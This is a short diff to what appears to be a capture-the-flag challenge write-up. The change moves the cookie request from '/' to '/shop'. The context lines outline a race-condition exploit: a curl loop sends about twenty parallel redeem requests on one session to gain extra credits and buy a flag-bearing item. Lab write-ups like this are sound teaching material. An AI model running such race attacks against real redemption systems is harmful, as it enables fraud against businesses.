@@ -30,7 +30,7 @@ credits. Two or more wins → ≥ 200 credits → you can buy the 150-credit car
 
 ## Exploit
 
-1. Load `/` once to get a session cookie.
+1. Load `/shop` once to get a session cookie.
 2. Send ~20 `POST /redeem` **in parallel**, reusing the same cookie.
 3. `POST /buy {"id":"sidi-bou-said"}` — the flag is in the response.
 
@@ -47,7 +47,7 @@ Expected:
 curl version:
 ```bash
 # grab a cookie
-curl -s -c jar http://<host>:<port>/ >/dev/null
+curl -s -c jar http://<host>:<port>/shop >/dev/null
 # hammer redeem in parallel
 for i in $(seq 20); do curl -s -b jar -X POST http://<host>:<port>/redeem & done; wait
 # buy the card
